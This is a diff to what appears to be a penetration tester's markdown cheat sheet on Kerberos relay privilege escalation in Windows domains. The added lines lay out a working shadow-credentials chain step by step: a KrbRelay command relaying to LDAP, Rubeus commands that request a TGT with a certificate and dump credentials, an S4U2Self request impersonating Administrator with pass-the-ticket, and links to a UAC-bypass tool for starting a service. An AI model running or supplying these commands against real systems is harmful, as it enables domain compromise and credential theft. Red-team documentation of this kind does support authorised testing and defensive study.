@@ -60,6 +60,7 @@ Rubeus.exe s4u /user:<computer account>$ /impersonateuser:Administrator /msdsspn
 ## Use the ST to create and start a new service 
 
 https://gist.github.com/tyranid/c24cfd1bd141d14d4925043ee7e03c82
+https://github.com/rasta-mouse/SCMUACBypass
 
 # Manual attack - Shadow credentials
 
@@ -78,5 +79,24 @@ CheckPort.exe
 ## Execute KrbRelay 
 
 ```
-KrbRelay.exe -spn ldap/<domain name> -clsid 90f18417-f0f1-484e-9d3c-59dceee5dbd8 -shadowcred -port <output from CheckPort.exe>
+KrbRelay.exe -spn ldap/<dc.domain name> -clsid 90f18417-f0f1-484e-9d3c-59dceee5dbd8 -shadowcred -port <output from CheckPort.exe>
 ```
+
+## Run Rubeus to get TGT 
+
+* The KrbRelay command will give a Rubeus command to run
+
+```
+Rubeus.exe asktgt /user:<user> /certificate:<certificate> /password:"<password>" /getcredentials /show /nowrap
+```
+
+## Perform S4U2SELF to obtain host service ticket
+
+```
+Rubeus.exe s4u /impersonateuser:Administrator /self /altservice:host/<computer>$ /user:<computer account> /ticket:<ticket> /ptt
+```
+
+## Use the ST to create and start a new service 
+
+https://gist.github.com/tyranid/c24cfd1bd141d14d4925043ee7e03c82
+https://github.com/rasta-mouse/SCMUACBypass
